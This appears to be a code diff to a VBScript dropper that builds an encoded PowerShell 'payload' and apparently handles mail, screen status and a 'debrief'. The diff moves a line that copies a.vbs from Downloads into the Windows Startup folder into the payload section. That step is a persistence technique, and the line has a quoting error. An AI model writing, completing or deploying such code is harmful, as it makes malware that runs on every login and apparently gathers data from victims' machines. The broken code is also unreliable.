@@ -10,7 +10,6 @@ Dim payload, mailPayload, result, failed, mailStatus, debrief, screenStatus
 
 On Error Resume Next
 Err.Clear
-Move-Item -LiteralPath "$env:USERPROFILE\Downloads\a.vbs -Destination ([Environment]::GetFolderPath('Startup')) -ErrorAction Stop
 Set fso = CreateObject("Scripting.FileSystemObject")
 Set shell = CreateObject("WScript.Shell")
 failed = (Err.Number <> 0)
@@ -153,6 +152,7 @@ Function EncodePowerShell(text)
 End Function
 
 ' Main PowerShell payload. Keep the 'PS| prefix.
+'PS|Move-Item -LiteralPath "$env:USERPROFILE\Downloads\a.vbs -Destination ([Environment]::GetFolderPath('Startup')) -ErrorAction Stop
 'PS|$ErrorActionPreference = 'Stop'
 'PS|$window = $null
 'PS|$timer = $null
